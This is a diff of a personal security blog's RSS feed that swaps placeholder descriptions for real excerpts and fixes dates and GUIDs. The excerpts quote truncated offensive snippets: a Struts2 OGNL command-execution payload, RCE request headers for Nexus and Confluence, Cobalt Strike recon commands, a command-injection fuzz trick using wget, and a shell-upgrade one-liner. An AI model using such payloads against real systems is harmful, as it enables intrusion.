         <link>https://bin4xin.github.io/about/Dynamic-analysis-of-java-framework-code/</link>
-        <guid isPermaLink="true">/about/Dynamic-analysis-of-java-framework-code/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Dynamic-analysis-of-java-framework-code/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 「vulnhub」：GainPower靶场渗透历程</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/12/2
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Vulnhub靶机练习，记录从信息收集到获取root权限的完整过程。靶机涉及SSH爆破、sudo提权、crontab利用、zip密码破解等多个知识点。 靶机信息 靶机名称：GainPower 难度：中等 目标：获取root权限 攻击机：Kali Linux 信息收集 nmap扫描 nmap -sC -sV -O &amp;lt;target_ip&amp;gt; PORT STATE SERVICE VERSION 22/tcp open ssh OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0) 80/tcp open http Apa…</description>
+        <pubDate>Wed, 02 Dec 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/GainPower/walkthrough/</link>
-        <guid isPermaLink="true">/blog/GainPower/walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/GainPower/walkthrough/</guid>
         
         
         <category>blog</category>
@@ -1617,15 +1613,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「PHP」:部署一揽子问题记录</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/11/25
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>[Wed Nov 25 17:19:33.475439 2020] [php7:notice] [pid 11872] [client 10.211.55.2:53568] PHP Notice: Undefined index: step in /var/www/ html/code/BabyOnline1/setup/setupwizard.php on line 4 [Wed Nov 25 17:19:33.475577 2020] [php7:error] [pid 11872] [client 10.211.55.2:53568] PHP Fatal error: Uncaught…</description>
+        <pubDate>Wed, 25 Nov 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/php-depoly/</link>
-        <guid isPermaLink="true">/blog/2020/php-depoly/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/php-depoly/</guid>
         
         
         <category>blog</category>
@@ -1638,75 +1634,75 @@
         
       </item>
     
+      
       <item>
-        <title>about: Springboot Memory Files Heapdump Analysis</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/11/24
-        
-        </pubDate>
+        <title>about: SpringBoot-Memory-files-heapdump-Analysis</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>思路：heapdump文件分析历程 本文通过下面三个问题进行技术分享： 在哪些地方可以发现？关于SpringBoot的一些参考 Spring Boot框架渗透参考 发现了怎么找到她？heapdump文件下载路由 spring boot v1版本： https://url-to-spring-boot-error/heapdump spring boot v2版本： https://url-to-spring-boot-error/actuator/heapdump 实际情况中不同的生产环境有所差异，所以建议针对actuator结点作为分割点来进行判别，即标识错误页面出现的路由来进行层级爆破，…</description>
+        <pubDate>Tue, 24 Nov 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/SpringBoot-Memory-files-heapdump-Analysis/</link>
-        <guid isPermaLink="true">/about/SpringBoot-Memory-files-heapdump-Analysis/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/SpringBoot-Memory-files-heapdump-Analysis/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>daily: 《舌尖上的中国》经典解说词</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/11/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>东方和西方，江南和塞北。人们的迁徙促成了食物的相逢，食物的离合见证了人的聚散。 半身闯荡，带来家业丰厚，儿孙满堂，行走一生的脚步，起点，终点，归根到底都是家所在的地方，这是中国人秉持千年的信仰，朴素，但有力量。 在厨房里，五味的最佳存在方式，并不是让其中有某一味显得格外突出，而是五味的调和以及平衡，不仅是中国历代厨师和中医不断寻求的完美状态，也是中国在为人处世、甚至在治国经世上所追求的理想境界。 传承中国文化的不仅仅是唐诗宋词京剧昆曲，它包含着与我们生活相关的每一个细节。 一勺鱼酱，足以让最平常的食材陡然变得酸楚动人，这是一年中最美味的团聚，也注定是一顿百感交集的晚餐。</description>
+        <pubDate>Wed, 11 Nov 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/daily/2020/daily-post-test-article/</link>
-        <guid isPermaLink="true">/daily/2020/daily-post-test-article/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/daily/2020/daily-post-test-article/</guid>
         
         
         <category>daily</category>
         
       </item>
     
+      
       <item>
-        <title>about: Struts2deser</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/11/7
-        
-        </pubDate>
+        <title>about: Struts2Deser</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Struts2 Deser 写在文前： 本文是对 Struts2 框架表达式注入 / 反序列化这条攻击线的系统梳理。 第一小结是框架视角：Struts2 的历史、核心组件与使用场景； 第二小结是代码视角：Java 反序列化的调用帧，以及 Struts2 中真实的 OGNL 求值点； 第三小结是开发视角：框架作者为什么要这么写，以及开发者该怎么修； 第四小结是实战视角：从表达式计算注入到最终拿到 Shell。 ——致勤奋的所有人 不一样的STRUTS2框架浅析思路梳理       STRUTS2框架简介以及相关用途 反序列化分析 为什么写这样的代码 反序列化实战 ✅简介：关于STRUTS2的历…</description>
+        <pubDate>Sat, 07 Nov 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Struts2Deser/</link>
-        <guid isPermaLink="true">/about/Struts2Deser/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Struts2Deser/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Sql Injection</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/10/29
-        
-        </pubDate>
+        <title>about: SQL注入原理分析</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>SQL注入原理分析：全类型数据库靶场搭建 零：Oracle数据库注入靶场搭建 使用docker进行oracle数据库渗透测试，测试环境拓扑如下： 0x01：Oracle服务启动 # Oracle 数据库配置一览 数据库镜像启动 #docker下载oracle数据库镜像 docker pull registry.cn-hangzhou.aliyuncs.com/qida/oracle-xe-11g #docker将镜像加载到名称为oracle的容器后台运行，并映射镜像1521端口到本地1521端口 docker run -d -p 1521:1521 --name oracle registr…</description>
+        <pubDate>Thu, 29 Oct 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/ALL-SQL-INJECTION-ANALYSIS/</link>
-        <guid isPermaLink="true">/about/ALL-SQL-INJECTION-ANALYSIS/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/ALL-SQL-INJECTION-ANALYSIS/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 有关于网络安全行业的一些思考</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/09/25
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Under construction 在当今网络安全行业趋于商业化的时代，如何能够保持一颗赤忱之心： 当今网络安全之趋势，当在国家安全的大前提下： 教育行业应作为网络安全的”活水源头”，为这个年轻的行业输入足够的年轻血液，所以在此刻： 应当充分发挥教育职能的同时，对当下应用型、研究型专业的莘莘学子做有必要的引导； 因为当下很多学生、教师在当下行业无法认清自我，永远无法在正确的时间，做正确的事； 企业在这其中也扮演重要角色： 显而易见的是，传统安全企业也面临着的抉择： 适应市场或者是自己选择游戏规则； 大部分传统安全厂商选择的是适应市场 安服需求；夺旗需求；应付工信部门检查等。。。 爱加密等厂…</description>
+        <pubDate>Fri, 25 Sep 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/thinking-about-net-Cyber-Security/</link>
-        <guid isPermaLink="true">/blog/2020/thinking-about-net-Cyber-Security/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/thinking-about-net-Cyber-Security/</guid>
         
         <category>笔记</category>
         
@@ -1715,15 +1711,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 不得不谈的：「Spring Boot」未授权渗透</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/09/25
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>零：路由和版本 0x01：路由知识 Spring Boot 1.x 版本默认内置路由的根路径以 / 开始，2.x 则统一以 /actuator 开始 有些程序员会自定义 /manage、/management 或 项目相关名称 为根路径 默认内置路由名字，如 /env 有时候也会被程序员修改，如修改成 /appenv 0x02：版本知识 Spring Cloud 是基于 Spring Boot 来进行构建服务，并提供如配置管理、服务注册与发现、智能路由等常见功能的帮助快速开发分布式系统的系列框架的有序集合。 常见组件的版本相互依赖关系： 依赖项 版本列表及依赖组件版本 spring-boot…</description>
+        <pubDate>Fri, 25 Sep 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/spring-boot-vuln-summary/</link>
-        <guid isPermaLink="true">/blog/2020/spring-boot-vuln-summary/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/spring-boot-vuln-summary/</guid>
         
         <category>src</category>
         
@@ -1738,15 +1734,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「排错」：Docker启动vulnhub报错排错</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/09/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>最近在做靶场漏洞复现的时候发现了一个由web虚拟机和db虚拟机一起跑起来的联动靶场环境，下载完镜像后总是报错，思前想后都没办法，于是只能自己来解决问题，虽然结果令人大失所望，但是过程还是挺让人有成就感的，就记录了一下。 #docker启服务 进入相对应的靶场环境文件夹下起靶场： bin4xin@bin4xin's MacbookPro CVE-2020-9402 % docker-compose up -d Creating network &quot;cve-2020-9402_default&quot; with the default driver Creating cve-2020-9402_db_1 …</description>
+        <pubDate>Fri, 11 Sep 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/docker-vulnhub-problems/</link>
-        <guid isPermaLink="true">/blog/2020/docker-vulnhub-problems/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/docker-vulnhub-problems/</guid>
         
         <category>docker</category>
         
@@ -1761,15 +1757,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「技巧」：Linux &amp; Unix Terminal小技巧</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/09/1
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>grep grep -n &quot;get_spg2lsf&quot; -r ./ 在当前文件夹下查找包含get_spg2lsf字符串的文件 vim 快速删除 1、删除每行前10个字符： :%s/^.\{10\}// 其中，%表示所有行，s表示替换，”%s”可用”1,$”代替（下同）； 正则表达式”/^.{10}//”中，^表示行首；”.”表示要删除的字符个数，”.{10}“表示删除10个字符，可用10个”.”表示； 2、删除每行后10个字符 :%s/.\{10\}$// 字符串替换 vi/vim 中可以使用 :s 命令来替换字符串。 　　:s/vivian/sky/ 替换当前行第一个 vivian 为 sk…</description>
+        <pubDate>Tue, 01 Sep 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/vim-2-usage/</link>
-        <guid isPermaLink="true">/blog/2020/vim-2-usage/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/vim-2-usage/</guid>
         
         <category>笔记</category>
         
@@ -1782,15 +1778,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Src」：Nexus-Repository-Manager3 漏洞复现总结</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/08/23
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>简单记录关于Nexus Repository Manager 3的POC代码，主要涉及OGNL注入导致的RCE漏洞。 POST /service/extdirect HTTP/1.1 Host: vuln_ip sUser-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:79.0) Gecko/20100101 Firefox/79.0 Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8 Accept-Languag…</description>
+        <pubDate>Sun, 23 Aug 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/Nexus/vuln-Cve/</link>
-        <guid isPermaLink="true">/blog/2020/Nexus/vuln-Cve/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/Nexus/vuln-Cve/</guid>
         
         
         <category>blog</category>
@@ -1807,15 +1803,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「漏洞复现」:Apache-Solr &amp; ActiveMQ RCE漏洞复现</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/08/22
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文记录Apache组件的两个RCE漏洞复现：Apache Solr Velocity模板注入RCE（CVE-2019-17558）和Apache ActiveMQ未授权访问漏洞。 0x00 Apache Solr Velocity模板注入RCE CVE编号：CVE-2019-17558 影响版本：Apache Solr 5.0.0 ~ 8.3.1 漏洞原理：通过Solr Config API启用VelocityResponseWriter组件，利用Velocity模板注入实现远程代码执行 漏洞分析 Solr默认集成VelocityResponseWriter组件，但在solrconfig.…</description>
+        <pubDate>Sat, 22 Aug 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/Apache/vuln-Cve/</link>
-        <guid isPermaLink="true">/blog/2020/Apache/vuln-Cve/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/Apache/vuln-Cve/</guid>
         
         
         <category>blog</category>
@@ -1830,15 +1826,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「漏洞复现」:Jackson反序列化漏洞利用总结</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/08/14
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Jackson是Java生态中最流行的JSON序列化/反序列化库之一。当目标使用了enableDefaultTyping()或@JsonTypeInfo注解时，攻击者可通过构造恶意JSON实现任意代码执行。本文记录Jackson反序列化漏洞的识别、利用与实战踩坑。 0x00 区分 Fastjson 和 Jackson 在实际渗透测试中，首先需要判断目标使用的是Fastjson还是Jackson，两者的错误行为不同： 发送如下请求，包含多余的key： POST /api/endpoint HTTP/1.1 Content-Type: application/json {&quot;name&quot;:&quot;S&quot;, …</description>
+        <pubDate>Fri, 14 Aug 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/json/vuln-Cve/</link>
-        <guid isPermaLink="true">/blog/2020/json/vuln-Cve/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/json/vuln-Cve/</guid>
         
         
         <category>blog</category>
@@ -1855,15 +1851,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Src」:Confluence漏洞复现总结</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/07/23
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>0x00 Confluence未授权RCE (CVE-2019-3396) 影响版本：Confluence Server &amp;amp; Data Center 6.6.0 ~ 6.6.13, 6.7.0 ~ 6.13.4, 6.14.0 ~ 6.14.3 漏洞类型：服务端模板注入（SSTI）+ 远程文件包含 文件读取 POST /confluence/rest/tinymce/1/macro/preview {&quot;contentId&quot;:&quot;786457&quot;,&quot;macro&quot;:{&quot;name&quot;:&quot;widget&quot;,&quot;body&quot;:&quot;&quot;,&quot;params&quot;:{&quot;url&quot;:&quot;https://www.viddler.…</description>
+        <pubDate>Thu, 23 Jul 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/Confluence/vuln-Cve/</link>
-        <guid isPermaLink="true">/blog/2020/Confluence/vuln-Cve/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/Confluence/vuln-Cve/</guid>
         
         
         <category>blog</category>
@@ -1878,15 +1874,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「CS」:内网渗透工具学习笔记</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/06/22
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>内网渗透中，工具的使用只是手段，理解原理才是根本。本文记录在内网渗透场景下常用工具的使用方法与思路。 0x00 信息收集 进入内网后的第一件事：信息收集。 网络拓扑探测 # 获取当前主机网络信息 shell ipconfig /all shell route print shell arp -a # 域环境信息 shell net view /domain shell net group &quot;Domain Controllers&quot; /domain shell nltest /domain_trusts 端口扫描 Cobalt Strike内置的portscan功能： # Beacon中执行端口…</description>
+        <pubDate>Mon, 22 Jun 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/C-S/use/internet-Inside/</link>
-        <guid isPermaLink="true">/blog/2020/C-S/use/internet-Inside/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/C-S/use/internet-Inside/</guid>
         
         
         <category>blog</category>
@@ -1901,15 +1897,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安全工具」:A-Web_Vuln_Scan和aq域名爆破工具</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/06/21
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>aq域名工具 此处仅仅对于aq工具的报错进行部分记录，若存在无法解决的问题可以自行查询其他师傅的文章。 gem换源 gem安装软件之前一定要换源； gem sources --add https://gems.ruby-china.com/ --remove https://rubygems.org/ npm config set registry https://registry.npm.taobao.org 依赖报错 gem install aquatone &amp;amp;&amp;amp; npm install electron &amp;amp;&amp;amp; npm install nightmare …</description>
+        <pubDate>Sun, 21 Jun 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/usetools-in-linux(aq+awvs)-server/</link>
-        <guid isPermaLink="true">/blog/2020/usetools-in-linux(aq+awvs)-server/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/usetools-in-linux(aq+awvs)-server/</guid>
         
         <category>笔记</category>
         
@@ -1922,15 +1918,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Fuzz」:浅谈一些模糊匹配搜集信息的技巧</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/06/10
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>写在文前： 我们在web攻防期间有很多时候有一种感觉：那就是遇到rce漏洞时，bp放包的时候有一种隐隐的感觉，有的时候bp的反包字节大小莫名其妙的怪异，有经验的老师傅就索性直接跑RCE的fuzz字典，所以本篇就日常记录一些有关于web攻防期间的一些fuzz技巧 服务器RCE的fuzz技巧 Windows机器的fuzz 即我们可以在关键参数后面使用管道符号和连接符fuzz命令执行实现我们的盲打： ||和&amp;amp; linux机器的fuzz 同上 ||和&amp;amp; Linux下过滤空格可以使用: ${IFS},$IFS,$IFS$9 JSON格式下的测试: \u000awget\u0020 ht…</description>
+        <pubDate>Wed, 10 Jun 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/learn-to-fuzz/</link>
-        <guid isPermaLink="true">/blog/2020/learn-to-fuzz/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/learn-to-fuzz/</guid>
         
         <category>笔记</category>
         
@@ -1943,15 +1939,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「信息搜集」:漫谈一些在内网的信息搜集技巧</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/06/8
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>经历过几次HW行动，每次HW都运气较好可以拿到服务器，于是每次公司的内网渗透的任务就交给我，记录一下对于内网的信息搜集过程，以及在此过程中我自己所积累的小技巧。 2021年 3月19日 星期五 16时37分27秒 CST更新 重构了部分小结的展示： 重新调整了文章的阐述框架，尽可能从实战角度出发，进行章节安排； 尽量使得前后小结更加紧凑，阐述逻辑更加清晰。 加入了尽可能多的markdown语法，文章结构清晰的同时，让页面更加赏心悦目。 写在文前： 年后回来就一直在肝代码，肝的快失去信心了；正好三月中旬有场全国范围的攻防演练，就来重新拾起信心～演练结束再肝代码再失去信心，循环往复=。= 本文着…</description>
+        <pubDate>Mon, 08 Jun 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/inside-internet-walk-through/</link>
-        <guid isPermaLink="true">/blog/2020/inside-internet-walk-through/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/inside-internet-walk-through/</guid>
         
         <category>Vulnhub</category>
         
@@ -1964,30 +1960,30 @@
         
       </item>
     
+      
       <item>
-        <title>about: Javadeser</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/06/7
-        
-        </pubDate>
+        <title>about: javaDeser</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Java 反序列化浅谈 序列化和反序列化是一种常见的编程思想； php、python也都存在此种机制。序列化就是将对象转化成字节流，便于保存在内存、文件或者数据库中(保存此对象的状态)。 反序列化就是将字节流转化为对象。 我们来做个简单的小实验： 定义People class -&amp;gt; name、age，在web中很常见： import java.io.Serializable; public class People implements Serializable { public String name; public int age; public String getName() …</description>
+        <pubDate>Sun, 07 Jun 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/javaDeser/</link>
-        <guid isPermaLink="true">/about/javaDeser/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/javaDeser/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 「Docker」:use docker elegant:)</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/27
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>网上有很多关于vulhub的docker构建教程，就不重复造轮子了。记录一些日常使用dokcer遇到的问题 docker常用 连接重置 Burp Suite Professional Error Connection reset 当前无法使用此页面 当前无法处理此请求。HTTP ERROR 503 之前做一个struts2/s2-057的漏洞复现，因为是自己的服务器就各种造，扫描器什么的一把梭。最后靶场被玩儿坏了。尝试能不能重装镜像解决:( 这里我随便拿了一个镜像举列子 docker images REPOSITORY TAG IMAGE ID CREATED SIZE xdebug-rce…</description>
+        <pubDate>Wed, 27 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/howto-use-docker-elegantly/</link>
-        <guid isPermaLink="true">/blog/2020/howto-use-docker-elegantly/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/howto-use-docker-elegantly/</guid>
         
         <category>Vulnhub</category>
         
@@ -2002,15 +1998,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Struts2」:Apache-Struts2框架漏洞复现</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/26
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>s2-001 struts2-001该漏洞因为用户提交表单数据并且验证失败时，后端会将用户之前提交的参数值使用OGNL表达式%{value}进行解析，然后重新填充到对应的表单数据中。 例如注册或登录页面，提交失败后端一般会默认返回之前提交的数据，由于后端使用 %{value} 对提交的数据执行了一次 OGNL 表达式解析，所以可以直接构造 Payload 进行命令执行。 影响版本：Struts 2.0.0 - Struts 2.0.8 payload代码 %25{#a=(new java.lang.ProcessBuilder(new java.lang.String[]{&quot;whoami&quot;}…</description>
+        <pubDate>Tue, 26 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/structs-2-vuln-poc/</link>
-        <guid isPermaLink="true">/blog/2020/structs-2-vuln-poc/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/structs-2-vuln-poc/</guid>
         
         <category>Vulnhub</category>
         
@@ -2025,15 +2021,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「BASH」:谈谈完全交互式的终端</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/20
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>写在前面，本方法适用于在反弹shell后把shell提升为完全交互式shell，也是自己实战了一段时间后摸索出来的，记一下笔记 完美的交互式shell python $ python -c &quot;import pty; pty.spawn('/bin/bash')&quot; # 输入 Ctrl+Z $ stty raw -echo $ fg $ reset $ export SHELL=bash # or export TERM=xterm-256color srcipt based on bash 同样的，我在网上也找到另外一种方式：script /dev/null/这样：同理，也可以通过同样的方式获…</description>
+        <pubDate>Wed, 20 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/how-to-get-TTY-terminal-in-linux/</link>
-        <guid isPermaLink="true">/blog/2020/how-to-get-TTY-terminal-in-linux/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/how-to-get-TTY-terminal-in-linux/</guid>
         
         <category>BASH</category>
         
@@ -2044,15 +2040,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「SQL注入」:MSSQL-SHELL后利用笔记</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/20
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>拿到SQL注入点后如何进一步利用？本文记录在MSSQL环境下通过sqlmap获取sql-shell后的常见操作，包括信息收集、权限判断、xp_cmdshell执行命令、以及os-shell的使用。 0x00 sqlmap基础注入 # 获取当前用户 sqlmap -r request.txt --current-user # 列出数据库 sqlmap -r request.txt --dbs # 列出指定数据库的表 sqlmap -r request.txt -D target_db --tables # 列出指定表的列 sqlmap -r request.txt -D target_db -…</description>
+        <pubDate>Wed, 20 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/SQL/SHELL/</link>
-        <guid isPermaLink="true">/blog/2020/SQL/SHELL/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2020/SQL/SHELL/</guid>
         
         
         <category>blog</category>
@@ -2069,15 +2065,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「fastjson」:浅谈json的反序列化</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/05/19
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>fastjson指纹特征 访问页面，查看反包是一个指定的json格式的数据。请求包： GET / HTTP/1.1 Host: underattack-host:8090 Cache-Control: max-age=0 DNT: 1 Upgrade-Insecure-Requests: 1 User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/81.0.4044.138 Safari/537.36 Accept: text/html,applic…</description>
+        <pubDate>Tue, 19 May 2020 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2020/fastjson-Deserialization-poc/</link>
